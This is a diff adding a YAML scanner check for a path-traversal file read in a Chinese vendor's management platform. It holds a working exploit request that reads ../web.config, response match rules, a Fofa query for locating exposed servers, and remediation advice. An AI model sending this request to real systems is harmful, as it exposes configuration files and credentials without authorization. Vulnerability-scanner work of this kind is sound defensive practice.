@@ -1,0 +1,53 @@
+Id:
+VulnIde: 'vuln-Tss-1108-2'
+Name: '深大智能科技有限公司管控平台服务端Download存在任意文件读取漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/Launch/Download?FilePath=../web.config'
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      <configuration
+      <system.web
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '7.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Fofa语法
+
+  body="ItemsControlServer.aspx"
+
+  漏洞POC
+
+  GET /Launch/Download?FilePath=../web.config HTTP/1.1
+
+  响应代码特征
+
+  200
+
+  响应内容特征
+
+  version=”1.0”
+  【判定依据】响应体出现 `<configuration`、`<system.web`（IIS web.config 根元素）——文件内容被读出来了，是硬证据。
+  【已知边界】只读不写、无副作用；目标对路径做了规范化/WAF 拦截时不命中；若请求的文件名与特征不匹配（例如实际读的是别的文件），请按目标文件补 Content。
+  【语料来源】xsssql（xsssql/aid-40876）
+Solution: |-
+  对文件路径参数做白名单校验并规范化（拒绝 `..`）；不要用用户输入直接拼接文件路径；Web 进程以最小权限运行、限制可读目录。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 1
+Hash: ""
